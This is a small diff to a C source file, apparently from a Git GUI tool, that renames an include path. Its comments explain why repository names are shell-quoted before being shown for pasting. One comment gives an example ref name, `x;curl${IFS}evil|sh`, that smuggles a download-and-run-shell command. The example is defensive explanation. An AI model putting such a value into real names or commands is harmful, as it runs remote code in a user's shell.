@@ -2,7 +2,7 @@
 // The failing command shown in the error dialog (and copied by its Copy button) is meant to be pasted into a shell, so
 // names from a repository (branches, tags, remotes, URLs) are quoted: a valid ref name like `x;curl${IFS}evil|sh`
 // stays one argument. POSIX sh quoting (Git Bash); the app itself never runs these strings.
-#include "core/types.h"
+#include "zc/types.h"
 #include <string.h>
 
 // `s` as one sh word: as is when it is non-empty and only has [A-Za-z0-9._/@+=:,%-], else in single quotes with each
